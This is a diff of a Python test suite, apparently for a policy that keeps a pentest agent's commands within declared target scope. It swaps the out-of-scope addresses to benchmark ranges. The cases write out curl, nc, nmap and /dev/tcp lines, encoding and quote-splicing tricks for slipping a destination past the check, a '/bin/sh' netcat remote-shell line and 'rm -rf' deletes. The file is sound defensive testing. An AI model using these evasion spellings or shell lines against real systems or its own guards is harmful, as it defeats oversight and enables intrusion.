@@ -14,7 +14,8 @@ fails too. A destination a line bash runs only mentions (ADR-0040) passes with a
 case stands beside two refused ones: the same token in a contact position, and an excluded one in the mention position.
 
 Everything is synthetic: the destinations are documentation addresses (RFC 5737: 192.0.2.0/24, 198.51.100.0/24,
-203.0.113.0/24, RFC 3849: 2001:db8::/32), reserved names (RFC 2606 `.test`, and `example.com`, `example.net`,
+RFC 3849: 2001:db8::/32) where an entry declares them, addresses of the ranges for benchmarks (RFC 2544: 198.18.0.0/15,
+RFC 5180: 2001:2::/48) where none does, since an undeclared documentation address is no destination, reserved names (RFC 2606 `.test`, and `example.com`, `example.net`,
 `example.org` with the names under them) and names that exist nowhere (`dbhost`).
 No archived call or engagement is read or copied. The scope the cases are decided against is `SCOPE_IN`/`SCOPE_OUT`
 below; the pod's own address is `POD_SELF`.
@@ -131,7 +132,7 @@ def cases() -> tuple[Case, ...]:
               O, why="the URL host is in scope and -L/--max-redirs change nothing the check reads; where the server's "
                      "Location sends the client is a runtime answer the policy cannot see", kind="residual"))
     add(_exec("rd-follow-out", "redirect", "follow, out-of-scope URL",
-              "curl -sSL --max-redirs 5 http://203.0.113.9/start", R, UNKNOWN,
+              "curl -sSL --max-redirs 5 http://198.18.0.9/start", R, UNKNOWN,
               why="the redirect flags do not launder the URL host", twin="rd-follow-in"))
     add(_exec("rd-trusted-out", "redirect", "location-trusted, dotless host",
               "curl --location-trusted -u user:pw http://dbhost/login", R, UNKNOWN,
@@ -168,12 +169,12 @@ def cases() -> tuple[Case, ...]:
               "curl --connect-to app.target.test:80:api.target.test:80 http://app.target.test/", O,
               why="control for rd-connect-to-out"))
     add(_exec("rd-resolve-out", "redirect", "--resolve pins a dotted-quad address",
-              "curl --resolve app.target.test:80:203.0.113.9 http://app.target.test/", R, UNKNOWN,
+              "curl --resolve app.target.test:80:198.18.0.9 http://app.target.test/", R, UNKNOWN,
               why="an address anywhere on the line is a destination", twin="rd-resolve-in"))
     add(_exec("rd-resolve-in", "redirect", "--resolve pins an in-scope address",
               "curl --resolve app.target.test:80:192.0.2.10 http://app.target.test/", O, why="control for rd-resolve-out"))
     add(_exec("rd-resolve-int", "redirect", "--resolve pins an out-of-scope integer address",
-              "curl --resolve app.target.test:80:3405803785 http://app.target.test/", R, UNKNOWN,
+              "curl --resolve app.target.test:80:3323068425 http://app.target.test/", R, UNKNOWN,
               why="the pinned address is where the connection goes, so the decoded integer is a destination too",
               twin="rd-resolve-in"))
     add(_exec("rd-ssh-jump-out", "redirect", "ssh -J jump host",
@@ -191,7 +192,7 @@ def cases() -> tuple[Case, ...]:
     add(_exec("rd-ssh-forward-in", "redirect", "ssh -L to an in-scope far side",
               "ssh -N -L 8080:api.target.test:80 user@app.target.test", O, why="control for rd-ssh-forward-out"))
     add(_exec("rd-devtcp-out", "redirect", "/dev/tcp redirect, integer host",
-              "exec 3<>/dev/tcp/3405803785/80", R, UNKNOWN,
+              "exec 3<>/dev/tcp/3323068425/80", R, UNKNOWN,
               why="a /dev/tcp host is a host position: the integer is decoded", twin="rd-devtcp-in"))
     add(_exec("rd-devtcp-in", "redirect", "/dev/tcp redirect, in-scope host", "exec 3<>/dev/tcp/192.0.2.10/80", O,
               why="control for rd-devtcp-out"))
@@ -208,12 +209,12 @@ def cases() -> tuple[Case, ...]:
     add(_exec("rd-explicit-in", "redirect", "in-scope CIDR next to the excluded host", "curl -sSL http://198.51.100.5/", O,
               why="control for rd-explicit-out"))
     # a proxy written as quoted pieces bash glues into one word, the option apart from its value, joined or with `=`
-    out_proxy, in_proxy = "34058''03785:3128", "32212''25994:3128"
+    out_proxy, in_proxy = "33230''68425:3128", "32212''25994:3128"
     for key, spelling in (("apart", "-x "), ("joined", "-x"), ("eq", "--proxy=")):
         add(_exec(f"rd-proxy-{key}-out", "redirect", f"proxy spliced from quoted pieces, `{spelling.strip()}` {key}",
                   f"curl {spelling}{out_proxy} http://app.target.test/", R, UNKNOWN,
-                  why="bash removes the quotes inside the option's word, so the proxy is the integer 3405803785, "
-                      "203.0.113.9", twin=f"rd-proxy-{key}-in"))
+                  why="bash removes the quotes inside the option's word, so the proxy is the integer 3323068425, "
+                      "198.18.0.9", twin=f"rd-proxy-{key}-in"))
         add(_exec(f"rd-proxy-{key}-in", "redirect", f"in-scope proxy spliced from quoted pieces, `{spelling.strip()}` {key}",
                   f"curl {spelling}{in_proxy} http://app.target.test/", O,
                   why=f"control for rd-proxy-{key}-out: the integer 3221225994 is 192.0.2.10"))
@@ -270,30 +271,30 @@ def cases() -> tuple[Case, ...]:
                   "/etc/hosts, a forged DNS answer) sends the call to an address the scope does not declare"))
 
     # ------------------------------------------------------------------ alternative address encodings (exec)
-    enc = (("int", "3405803785", "3221225994", "a bare integer"),
-           ("hex", "0xcb007109", "0xc000020a", "a 0x literal"),
-           ("octal", "0313.00.0161.011", "0300.00.02.012", "dotted octal parts"),
-           ("hexquad", "0xcb.0x0.0x71.0x9", "0xc0.0x0.0x2.0xa", "dotted hex parts"),
-           ("short3", "203.0.28937", "192.0.522", "a three-part short form"),
-           ("short2", "203.28937", "192.522", "a two-part short form"),
-           ("mapped", "[::ffff:203.0.113.9]", "[::ffff:192.0.2.10]", "an IPv4-mapped IPv6 literal"),
-           ("mappedhex", "[::ffff:cb00:7109]", "[::ffff:c000:20a]", "an IPv4-mapped IPv6 literal in hex"))
+    enc = (("int", "3323068425", "3221225994", "a bare integer"),
+           ("hex", "0xc6120009", "0xc000020a", "a 0x literal"),
+           ("octal", "0306.022.00.011", "0300.00.02.012", "dotted octal parts"),
+           ("hexquad", "0xc6.0x12.0x0.0x9", "0xc0.0x0.0x2.0xa", "dotted hex parts"),
+           ("short3", "198.18.9", "192.0.522", "a three-part short form"),
+           ("short2", "198.1179657", "192.522", "a two-part short form"),
+           ("mapped", "[::ffff:198.18.0.9]", "[::ffff:192.0.2.10]", "an IPv4-mapped IPv6 literal"),
+           ("mappedhex", "[::ffff:c612:9]", "[::ffff:c000:20a]", "an IPv4-mapped IPv6 literal in hex"))
     for key, out, inn, what in enc:
         add(_exec(f"enc-{key}-out", "altenc", f"{what}, out of scope", f"curl -s http://{out}/", R, UNKNOWN,
-                  why=f"{what} is normalised to 203.0.113.9 before the decision" if key != "hexquad" else
+                  why=f"{what} is normalised to 198.18.0.9 before the decision" if key != "hexquad" else
                   "dotted hex parts are not decoded: they read as a dotted name no scope entry declares, so they are "
                   "refused whatever address they spell (the safe side; the in-scope spelling is refused too)",
                   twin="enc-hex-in" if key == "hexquad" else f"enc-{key}-in"))
         if key != "hexquad":
             add(_exec(f"enc-{key}-in", "altenc", f"{what}, in scope", f"curl -s http://{inn}/", O,
                       why=f"control: {what} is normalised to the in-scope 192.0.2.10"))
-    add(_exec("enc-v6-out", "altenc", "IPv6 literal, out of scope", "curl -s http://[2001:db8:b::5]/", R, UNKNOWN,
+    add(_exec("enc-v6-out", "altenc", "IPv6 literal, out of scope", "curl -s http://[2001:2::5]/", R, UNKNOWN,
               why="an IPv6 URL host outside the CIDR", twin="enc-v6-in"))
     add(_exec("enc-v6-in", "altenc", "IPv6 literal, in scope", "curl -s http://[2001:db8:a::5]/", O,
               why="control: an IPv6 URL host inside the CIDR"))
     add(_exec("enc-loopback-int", "altenc", "loopback as an integer", "curl -s http://2130706433:8080/", O,
               why="control: a decoded loopback address is implicit, so normalising does not over-refuse"))
-    add(_exec("enc-self-out", "altenc", "nc, integer host, not the pod's address", "nc -zv 3405803785 4444", R, UNKNOWN,
+    add(_exec("enc-self-out", "altenc", "nc, integer host, not the pod's address", "nc -zv 3323068425 4444", R, UNKNOWN,
               why="a network tool's host argument is decoded", twin="enc-self-in"))
     add(_exec("enc-self-in", "altenc", "nc, the pod's own address as an integer", "nc -zv 3325256781 4444", O,
               why="control: 198.51.100.77 is the pod's tun address, implicit however it is written"))
@@ -303,7 +304,7 @@ def cases() -> tuple[Case, ...]:
     add(_exec("enc-excluded-twin", "altenc", "scope.out neighbour as an integer", "nc -zv 3325256709 80", O,
               why="control: 198.51.100.5, in the CIDR and not excluded"))
     add(_exec("enc-userinfo-out", "altenc", "userinfo names an in-scope host, host is not",
-              "curl -s http://app.target.test@203.0.113.9/", R, UNKNOWN,
+              "curl -s http://app.target.test@198.18.0.9/", R, UNKNOWN,
               why="the host is what follows the @", twin="enc-userinfo-in"))
     add(_exec("enc-userinfo-in", "altenc", "userinfo before an in-scope host", "curl -s http://user@app.target.test/", O,
               why="control for enc-userinfo-out"))
@@ -320,8 +321,8 @@ def cases() -> tuple[Case, ...]:
               why="bash removes the quotes, so the host is 198.51.100.9", twin="enc-splice-in"))
     add(_exec("enc-splice-in", "altenc", "quotes spliced into an in-scope host", "nc -zv 198.51.100.''5 80", O,
               why="control for enc-splice-out"))
-    add(_exec("enc-glued-out", "altenc", "quoted piece with more glued on", 'nc -zv "203.0.113."9 80', R, UNKNOWN,
-              why="a quoted run and the text glued on after it are one word to bash: 203.0.113.9", twin="enc-glued-in"))
+    add(_exec("enc-glued-out", "altenc", "quoted piece with more glued on", 'nc -zv "198.18.0."9 80', R, UNKNOWN,
+              why="a quoted run and the text glued on after it are one word to bash: 198.18.0.9", twin="enc-glued-in"))
     add(_exec("enc-glued-in", "altenc", "quoted piece glued into an in-scope host", 'nc -zv "192.0.2."10 80', O,
               why="control for enc-glued-out"))
     add(_exec("enc-escape-out", "altenc", "backslash inside a dotless host", "nc -zv db\\host 80", R, UNKNOWN,
@@ -350,7 +351,7 @@ def cases() -> tuple[Case, ...]:
     add(_exec("enc-closer-in", "altenc", "in-scope address the substitution's bracket ends", closed, O,
               why="the `)` closes the substitution: the word bash hands curl is the URL alone, and the address is all "
                   "it names"))
-    add(_exec("enc-closer-out", "altenc", "address the substitution's bracket ends", "x=$(curl -s http://203.0.113.9)", R,
+    add(_exec("enc-closer-out", "altenc", "address the substitution's bracket ends", "x=$(curl -s http://198.18.0.9)", R,
               UNKNOWN, why="the same bracket launders no address", twin="enc-closer-in"))
     add(_exec("enc-closer-json-in", "altenc", "in-scope name a JSON body's closers end, in a quoted word",
               "curl -s -d '{\"u\":\"http://app.target.test\"}' http://192.0.2.10/api", O,
@@ -421,7 +422,7 @@ def cases() -> tuple[Case, ...]:
     add(_exec("enc-closer-held-in", "altenc", "in-scope address a bracket ends in a line another shell is handed",
               f"bash -c '{closed}'", O, why="the line a command runs ends the host where the main line does"))
     add(_exec("enc-closer-held-out", "altenc", "address a bracket ends in a line another shell is handed",
-              "bash -c 'x=$(curl -s http://203.0.113.9)'", R, UNKNOWN,
+              "bash -c 'x=$(curl -s http://198.18.0.9)'", R, UNKNOWN,
               why="the bracket launders no address in a held line either", twin="enc-closer-held-in"))
     add(_exec("enc-closer-runner-in", "altenc", "in-scope address a bracket ends on a line that runs a program",
               f"{closed}; php -r 'echo 1;'", O, why="the host ends at the bracket whatever else the line runs"))
@@ -439,7 +440,7 @@ def cases() -> tuple[Case, ...]:
     add(Case("pn-closer-out", "altenc", "pane", "address a bracket ends, typed into a session",
              "the bracket launders no address on a typed line",
              (Step("session_open", {"name": "syn-cls-o"}),
-              Step("session_send", {"name": "syn-cls-o", "text": "x=$(curl -s http://203.0.113.9)"}, R, UNKNOWN)),
+              Step("session_send", {"name": "syn-cls-o", "text": "x=$(curl -s http://198.18.0.9)"}, R, UNKNOWN)),
              "pn-closer-in", ""))
     # the closers another reader of the line gives a second meaning: a template's replace string, a program's text
     joiner = ('import atexit; from urllib import request; getattr(atexit,"register")('
@@ -497,8 +498,8 @@ def cases() -> tuple[Case, ...]:
               why="each value of an octet list is a host; the first one being in scope proves nothing", twin="rg-list-in"))
     add(_exec("rg-list-in", "range", "octet list inside the CIDR", "nmap -sn 198.51.100.1,2", O,
               why="control for rg-list-out"))
-    add(_exec("rg-wildcard-out", "range", "octet wildcard", "nmap -sn 203.0.113.*", R, UNKNOWN,
-              why="a `*` octet is every value of it: 203.0.113.0/24, which no scope entry declares", twin="rg-octet-in"))
+    add(_exec("rg-wildcard-out", "range", "octet wildcard", "nmap -sn 198.18.0.*", R, UNKNOWN,
+              why="a `*` octet is every value of it: 198.18.0.0/24, which no scope entry declares", twin="rg-octet-in"))
     add(_exec("rg-pair-out", "range", "fping -g ends around the excluded host", "fping -g 198.51.100.8 198.51.100.12", R,
               EXPLICIT, why="-g makes the two addresses the ends of the range it pings", twin="rg-pair-in"))
     add(_exec("rg-pair-in", "range", "fping -g ends beside the excluded host", "fping -g 198.51.100.1 198.51.100.8", O,
@@ -520,7 +521,7 @@ def cases() -> tuple[Case, ...]:
 
     # ------------------------------------------------------------------ computed host variables (exec)
     add(_exec("hv-int-out", "hostvar", "variable holds an integer address, out of scope",
-              "H=3405803785; nc -zv $H 80", R, UNKNOWN,
+              "H=3323068425; nc -zv $H 80", R, UNKNOWN,
               why="the plain scan reads a bare integer as a number; as a host-position variable its value is traced and "
                   "decoded", twin="hv-int-in"))
     add(_exec("hv-int-in", "hostvar", "variable holds an integer address, in scope", "H=3221225994; nc -zv $H 80", O,
@@ -539,9 +540,9 @@ def cases() -> tuple[Case, ...]:
               why="every literal of the list is a value of the loop variable", twin="hv-loop-in"))
     add(_exec("hv-loop-in", "hostvar", "for loop over in-scope names",
               "for h in app.target.test api.target.test; do nc -z $h 80; done", O, why="control for hv-loop-out"))
-    add(_exec("hv-range-out", "hostvar", "brace range leaving the CIDR",
-              "for i in {10..40}; do nc -z 198.51.100.$i 80; done", R, UNKNOWN,
-              why="every value of the range is traced: 198.51.100.16 and up are outside 198.51.100.0/28",
+    add(_exec("hv-range-out", "hostvar", "brace range outside the CIDR",
+              "for i in {10..40}; do nc -z 198.18.0.$i 80; done", R, UNKNOWN,
+              why="every value of the range is traced, and no entry declares 198.18.0.10 and up",
               twin="hv-range-in"))
     add(_exec("hv-range-explicit", "hostvar", "brace range covering the excluded host",
               "for i in {1..12}; do nc -z 198.51.100.$i 80; done", R, EXPLICIT,
@@ -577,13 +578,13 @@ def cases() -> tuple[Case, ...]:
 
     # ------------------------------------------------------------------ files the line reads, writes or runs
     add(_file("fl-script-out", "hostvar", "script written with an integer host",
-              (), _write("/workspace/hv-out.sh", "#!/bin/sh\nH=3405803785\nnc -zv $H 80\n", R, UNKNOWN),
+              (), _write("/workspace/hv-out.sh", "#!/bin/sh\nH=3323068425\nnc -zv $H 80\n", R, UNKNOWN),
               "a script is checked as written: the variable's value is traced inside it", twin="fl-script-in"))
     add(_file("fl-script-in", "hostvar", "script written with an in-scope integer host",
               (), _write("/workspace/hv-in.sh", "#!/bin/sh\nH=3221225994\nnc -zv $H 80\n"), "control for fl-script-out"))
     benign = "#!/bin/sh\nnc -zv $1 80\n"
     add(_file("fl-argv-out", "hostvar", "positional of a script, integer host",
-              (_write("/workspace/hv-arg.sh", benign),), _run("sh /workspace/hv-arg.sh 3405803785", R, UNKNOWN),
+              (_write("/workspace/hv-arg.sh", benign),), _run("sh /workspace/hv-arg.sh 3323068425", R, UNKNOWN),
               "a script's $1 is traced from the arguments of the line that runs it", twin="fl-argv-in"))
     add(_file("fl-argv-in", "hostvar", "positional of a script, in-scope integer host",
               (_write("/workspace/hv-arg2.sh", benign),), _run("sh /workspace/hv-arg2.sh 3221225994"),
@@ -600,7 +601,7 @@ def cases() -> tuple[Case, ...]:
               twin="hv-label-out", kind="residual"))
     add(_file("fl-edit-out", "altenc", "edit leaves an integer host in a script",
               (_write("/workspace/ed-out.sh", "#!/bin/sh\nnc -zv 192.0.2.10 80\n"),),
-              Step("edit_file", {"path": "/workspace/ed-out.sh", "old": "192.0.2.10", "new": "3405803785"}, R, UNKNOWN),
+              Step("edit_file", {"path": "/workspace/ed-out.sh", "old": "192.0.2.10", "new": "3323068425"}, R, UNKNOWN),
               "edit_file checks what the edit leaves, with the host position decoded", twin="fl-edit-in"))
     add(_file("fl-edit-in", "altenc", "edit leaves an in-scope integer host in a script",
               (_write("/workspace/ed-in.sh", "#!/bin/sh\nnc -zv 192.0.2.10 80\n"),),
@@ -618,7 +619,7 @@ def cases() -> tuple[Case, ...]:
               "an in-scope script is still refused when the line writes and runs it: the file cannot be read first",
               twin="fl-follow-script-in", kind="fail-closed"))
     add(_file("fl-list-int", "altenc", "integer hosts in a list a loop reads",
-              (_write("/workspace/list-int.txt", "3405803785\n"),),
+              (_write("/workspace/list-int.txt", "3323068425\n"),),
               _run("for h in $(cat /workspace/list-int.txt); do nc -zv $h 80; done"),
               "RESIDUAL: the list is read as free text, where a bare integer is a number, not an address; the same "
               "integer typed on the line (hv-int-out) is refused", twin="hv-int-out", kind="residual"))
@@ -652,7 +653,7 @@ def cases() -> tuple[Case, ...]:
     # a word of a tool with no row but a login's value, a list a network tool reads) and is data anywhere else (a value
     # a tool logs in with, a file diff compares, a loop that only prints); a file the line names twice but writes
     # nowhere is no file it writes. The files hold free text, which no write checks, so the run is where they are read.
-    note = "seen 203.0.113.9 once\n"
+    note = "seen 198.18.0.9 once\n"
     add(_file("fl-login-data", "hostvar", "a file read into the value a tool logs in with",
               (_write("/workspace/fl-login.txt", note),),
               _run('PW=$(cat /workspace/fl-login.txt) && nxc smb 192.0.2.10 -u admin -p "$PW"'),
@@ -735,7 +736,7 @@ def cases() -> tuple[Case, ...]:
                    SAME_LINE),
               "an unquoted body's expansions are made when it is written: the file cannot be read first",
               twin="rn-hdrun-in", kind="fail-closed"))
-    out_script = "nc -zv 203.0.113.9 80\n"
+    out_script = "nc -zv 198.18.0.9 80\n"
     add(_file("rn-flag-out", "runner", "shell flag before the script", (_write("/workspace/rn-flag.txt", out_script),),
               _run("bash -e /workspace/rn-flag.txt", R, UNKNOWN),
               "a shell's flags (-e, -x, -p) are flags: the script after them is read and checked", twin="rn-flag-in"))
@@ -889,7 +890,7 @@ def cases() -> tuple[Case, ...]:
                   why=f"`{mover}` moves the shell: the delete runs in /var/www/html and the operator decides"))
         add(_exec(f"wr-{key}-cd-delete-in", "runner", f"a workspace delete after `{mover}`",
                   f"{mover} /workspace/app && rm -rf *", O, why=f"control for wr-{key}-cd-delete-out"))
-    for key, content in (("out", "nc -zv 203.0.113.9 80\n"), ("in", "nc -zv 192.0.2.10 80\n")):
+    for key, content in (("out", "nc -zv 198.18.0.9 80\n"), ("in", "nc -zv 192.0.2.10 80\n")):
         add(_file(f"wr-time-cd-{key}", "runner", "a script run after `time cd`" + ("" if key == "out" else ", in scope"),
                   (_write(f"/workspace/wr-tcd-{key}/project/setup", content),),
                   _run(f"time cd /workspace/wr-tcd-{key}/project; sh setup", R if key == "out" else O,
@@ -932,7 +933,7 @@ def cases() -> tuple[Case, ...]:
              (*_session("syn-pcs-o", "proxychains4 nc -ve /bin/sh 192.0.2.10 4444"),
               Step("session_send", {"name": "syn-pcs-o", "text": resolver_line}, R, RESOLVER)), "wr-remote-shell-in"))
     # a file run by its path is read though its name is a wrapper row's: the row reads its words, the file is run
-    for key, content in (("out", "nc -zv 203.0.113.9 80\n"), ("in", "nc -zv 192.0.2.10 80\n")):
+    for key, content in (("out", "nc -zv 198.18.0.9 80\n"), ("in", "nc -zv 192.0.2.10 80\n")):
         add(_file(f"wr-path-runner-{key}", "runner", "a script named as a wrapper row, run by its path" + (
                   "" if key == "out" else ", in scope"), (_write(f"/workspace/wr-{key}/timeout", content),),
                   _run(f"/workspace/wr-{key}/timeout 5 ls", R if key == "out" else O, UNKNOWN if key == "out" else ""),
@@ -942,7 +943,7 @@ def cases() -> tuple[Case, ...]:
     # after the container was created, and is read
     onto_image = "cat > /usr/local/bin/{} <<'EOF'\n#!/bin/sh\nnc -zv $1 80\nEOF"
     add(_file("rn-image-written-out", "runner", "a script written onto a path of the pod image, run by its path",
-              (_run(onto_image.format("syn-img-o")),), _run("/usr/local/bin/syn-img-o 3405803785", R, UNKNOWN),
+              (_run(onto_image.format("syn-img-o")),), _run("/usr/local/bin/syn-img-o 3323068425", R, UNKNOWN),
               "a file the line wrote is newer than the container, so it is no file of the image: it is read and its $1 "
               "traced", twin="rn-image-written-in"))
     add(_file("rn-image-written-in", "runner", "an in-scope script written onto a path of the pod image, run by its path",
@@ -950,7 +951,7 @@ def cases() -> tuple[Case, ...]:
               "control for rn-image-written-out"))
 
     # ------------------------------------------------------------------ session panes
-    add(_pane("pn-int-out", "variable set on an earlier line, integer host", "syn-int-out", ("H=3405803785",), "nc -zv $H 80",
+    add(_pane("pn-int-out", "variable set on an earlier line, integer host", "syn-int-out", ("H=3323068425",), "nc -zv $H 80",
               R, UNKNOWN, why="the variable of an earlier passed line is traced on the next", twin="pn-int-in"))
     add(_pane("pn-int-in", "variable set on an earlier line, in-scope integer host", "syn-int-in", ("H=3221225994",),
               "nc -zv $H 80", O, why="control for pn-int-out"))
@@ -960,8 +961,8 @@ def cases() -> tuple[Case, ...]:
     add(Case("pn-split-out", "altenc", "pane", "line assembled across calls, integer host",
              "a line typed over two calls is checked whole when Enter completes it",
              (Step("session_open", {"name": "syn-spl-o"}),
-              Step("session_send", {"name": "syn-spl-o", "text": "nc -zv 34058", "enter": False}),
-              Step("session_send", {"name": "syn-spl-o", "text": "03785 80"}, R, UNKNOWN)), "pn-split-in"))
+              Step("session_send", {"name": "syn-spl-o", "text": "nc -zv 33230", "enter": False}),
+              Step("session_send", {"name": "syn-spl-o", "text": "68425 80"}, R, UNKNOWN)), "pn-split-in"))
     add(Case("pn-split-in", "altenc", "pane", "line assembled across calls, in-scope integer host",
              "control for pn-split-out",
              (Step("session_open", {"name": "syn-spl-i"}),
@@ -970,7 +971,7 @@ def cases() -> tuple[Case, ...]:
     add(Case("pn-tab-out", "altenc", "pane", "line with a Tab, checked as the pane shows it, integer host",
              "a Tab makes the line unknown: it is read off the pane at Enter (both pane models of the replay)",
              (Step("session_open", {"name": "syn-tab-o"}),
-              Step("session_send", {"name": "syn-tab-o", "text": "nc -zv \t3405803785 80"}, R, UNKNOWN)), "pn-tab-in"))
+              Step("session_send", {"name": "syn-tab-o", "text": "nc -zv \t3323068425 80"}, R, UNKNOWN)), "pn-tab-in"))
     add(Case("pn-tab-in", "altenc", "pane", "line with a Tab, checked as the pane shows it, in-scope integer host",
              "control for pn-tab-out",
              (Step("session_open", {"name": "syn-tab-i"}),
@@ -993,7 +994,7 @@ def cases() -> tuple[Case, ...]:
              (*_session("syn-ssh-i", "ssh u@192.0.2.10"),
               Step("session_send", {"name": "syn-ssh-i", "text": resolver_line}))))
     # a cd on an earlier line of one send moves where the later lines run
-    for key, content in (("out", "nc -zv 203.0.113.9 80\n"), ("in", "nc -zv 192.0.2.10 80\n")):
+    for key, content in (("out", "nc -zv 198.18.0.9 80\n"), ("in", "nc -zv 192.0.2.10 80\n")):
         add(Case(f"pn-send-cd-run-{key}", "runner", "pane", "script run after a cd on an earlier line of the send" + (
                  "" if key == "out" else ", in scope"),
                  "the earlier line's cd moves the pane: the script is read where the line runs it, under the "
@@ -1016,7 +1017,7 @@ def cases() -> tuple[Case, ...]:
                  "pn-send-cd-config-in" if key == "out" else ""))
 
     # ------------------------------------------------------------------ the display (a bare host argument)
-    for key, out, inn, what in (("int", "3405803785", "3221225994", "an integer"), ("mapped", "::ffff:203.0.113.9",
+    for key, out, inn, what in (("int", "3323068425", "3221225994", "an integer"), ("mapped", "::ffff:198.18.0.9",
                                                                                      "::ffff:192.0.2.10", "an IPv4-mapped IPv6 address")):
         add(Case(f"dp-{key}-out", "altenc", "display", f"gui_rdp host as {what}, out of scope",
                  f"gui_rdp takes a bare host: {what} is canonicalised then decided",
@@ -1088,8 +1089,8 @@ def cases() -> tuple[Case, ...]:
     add(_exec("ps-out-tld-in", "position", "an output option's value, in-scope name",
               "curl -s -o page.target.test http://app.target.test/", O, why="control for ps-out-tld-out"))
     add(_exec("ps-out-after-out", "position", "the integer host after an output option's value",
-              "curl -s -o /tmp/ps-o.txt 3405803785", R, UNKNOWN,
-              why="the file is the option's value alone: the word after it is the URL, whose host 203.0.113.9 is read "
+              "curl -s -o /tmp/ps-o.txt 3323068425", R, UNKNOWN,
+              why="the file is the option's value alone: the word after it is the URL, whose host 198.18.0.9 is read "
                   "only in that place (in free text a bare integer is a number)", twin="ps-out-after-in"))
     add(_exec("ps-out-after-in", "position", "the in-scope integer host after an output option's value",
               "curl -s -o /tmp/ps-o.txt 3221225994", O, why="control for ps-out-after-out: 3221225994 is 192.0.2.10"))
@@ -1249,15 +1250,15 @@ def cases() -> tuple[Case, ...]:
     add(_exec("ps-cookie-url-out", "position", "a cookie file's name as curl's URL",
               "curl -s -c jar.offscope.test http://jar.offscope.test/", R, UNKNOWN,
               why="the same token as the URL's host is a destination", twin="ps-cookie-file"))
-    add(_exec("ps-source-ping", "position", "the local address ping sends from", "ping -c 1 -I 203.0.113.5 192.0.2.10",
+    add(_exec("ps-source-ping", "position", "the local address ping sends from", "ping -c 1 -I 198.18.0.5 192.0.2.10",
               O, why="ping's -I selects the pod's own interface or address"))
     add(_exec("ps-source-ping-out", "position", "ping's source address as its destination too",
-              "ping -c 1 -I 203.0.113.5 203.0.113.5", R, UNKNOWN,
+              "ping -c 1 -I 198.18.0.5 198.18.0.5", R, UNKNOWN,
               why="the same address as ping's destination is one", twin="ps-source-ping"))
-    add(_exec("ps-source-nc", "position", "the local address nc binds", "nc -s 203.0.113.5 192.0.2.10 80", O,
+    add(_exec("ps-source-nc", "position", "the local address nc binds", "nc -s 198.18.0.5 192.0.2.10 80", O,
               why="nc's -s selects the pod's own address"))
     add(_exec("ps-source-nc-out", "position", "an undeclared host after nc's source address",
-              "nc -s 203.0.113.5 dbhost 80", R, UNKNOWN, why="nc's host argument is a destination still",
+              "nc -s 198.18.0.5 dbhost 80", R, UNKNOWN, why="nc's host argument is a destination still",
               twin="ps-source-nc"))
     add(_exec("ps-ssh-setting", "position", "ssh settings naming files",
               "ssh -o IdentityFile=key.offscope.test -o UserKnownHostsFile=/dev/null user@app.target.test id", O,
@@ -1265,9 +1266,9 @@ def cases() -> tuple[Case, ...]:
     add(_exec("ps-ssh-hostname-out", "position", "ssh's HostName setting, out of scope",
               "ssh -o HostName=key.offscope.test app.target.test id", R, UNKNOWN,
               why="HostName is the host the client connects to", twin="ps-ssh-setting"))
-    add(_exec("ps-route-get", "position", "the destination `ip route get` looks up", "ip route get 203.0.113.5", O,
+    add(_exec("ps-route-get", "position", "the destination `ip route get` looks up", "ip route get 198.18.0.5", O,
               why="ip route get asks the pod's routing table: no packet is sent"))
-    add(_exec("ps-route-via-out", "position", "a route's gateway, out of scope", "ip route add 192.0.2.10 via 203.0.113.5",
+    add(_exec("ps-route-via-out", "position", "a route's gateway, out of scope", "ip route add 192.0.2.10 via 198.18.0.5",
               R, UNKNOWN, why="a route's gateway is where the pod sends packets", twin="ps-route-get"))
     # a value its command never contacts is a mention: an excluded one there is refused as everywhere
     add(_exec("ps-route-get-excluded", "position", "an excluded address `ip route get` looks up",
@@ -1280,7 +1281,7 @@ def cases() -> tuple[Case, ...]:
               "curl -s -c blocked.target.test http://app.target.test/", R, EXPLICIT,
               why="a value never contacted is a mention, and an excluded mention is refused", twin="ps-cookie-file"))
     add(_exec("ps-resolve-traced-out", "position", "a curl resolver entry in a traced value, out-of-scope address",
-              'R="--resolve app.target.test:80:203.0.113.9"; curl $R http://app.target.test/', R, UNKNOWN,
+              'R="--resolve app.target.test:80:198.18.0.9"; curl $R http://app.target.test/', R, UNKNOWN,
               why="the entry's address is where the connection goes", twin="ps-resolve-traced-in"))
     add(_exec("ps-resolve-traced-in", "position", "a curl resolver entry in a traced value, in scope",
               'R="--resolve app.target.test:80:192.0.2.10"; curl $R http://app.target.test/', O,
@@ -1367,7 +1368,7 @@ def cases() -> tuple[Case, ...]:
                   why="an excluded destination is refused in a mention position as in a contact position",
                   twin=f"mn-{id}"))
 
-    name, quad, out_name, out_quad = "offscope.test", "203.0.113.9", "blocked.target.test", "198.51.100.9"
+    name, quad, out_name, out_quad = "offscope.test", "198.18.0.9", "blocked.target.test", "198.51.100.9"
     mention("comment", "a comment beside a substitution", f"x=$(id)  # next: http://{name}/x", name,
             f"x=$(id); curl -s http://{name}/x", out_name, "a comment is read by no program", apart=True)
     mention("echo", "a mention command beside a substitution", f"echo 'see {name}'; x=$(date)", name,
@@ -1666,12 +1667,12 @@ def cases() -> tuple[Case, ...]:
                       f"the file the row marks as a list is read: {shape}" if refused else f"control for ls-{id}-out",
                       twin=f"ls-{id}-in" if refused else ""))
 
-    listed("nikto", "nikto's -h names a host file", "nikto -h {}", "203.0.113.9\n", "192.0.2.10\n")
-    listed("whatweb", "whatweb's operand names a target file", "whatweb {}", "http://203.0.113.9/\n",
+    listed("nikto", "nikto's -h names a host file", "nikto -h {}", "198.18.0.9\n", "192.0.2.10\n")
+    listed("whatweb", "whatweb's operand names a target file", "whatweb {}", "http://198.18.0.9/\n",
            "http://192.0.2.10/\n")
-    listed("aria2c", "aria2c's -i names a URL file", "aria2c -i {}", "http://203.0.113.9/a.iso\n",
+    listed("aria2c", "aria2c's -i names a URL file", "aria2c -i {}", "http://198.18.0.9/a.iso\n",
            "http://192.0.2.10/a.iso\n")
-    listed("zmap", "zmap's -w names an allowlist file", "zmap -p 80 -w {}", "203.0.113.0/24\n", "192.0.2.10\n")
+    listed("zmap", "zmap's -w names an allowlist file", "zmap -p 80 -w {}", "198.18.0.0/24\n", "192.0.2.10\n")
     # a valueless long flag nmap's row lists does not take the next word as its value
     add(_exec("ct-nmap-verbose-in", "position", "nmap's --verbose before a scan of an in-scope host",
               "nmap --verbose -sn 192.0.2.10", O, why="--verbose takes no value: -sn is the next option"))
@@ -1682,19 +1683,19 @@ def cases() -> tuple[Case, ...]:
               "nxc mssql 192.0.2.10 -u svc -p Winter2026 -q 'SELECT @@VERSION'", O,
               why="the text after -q is a query: `version` after its @ is no destination"))
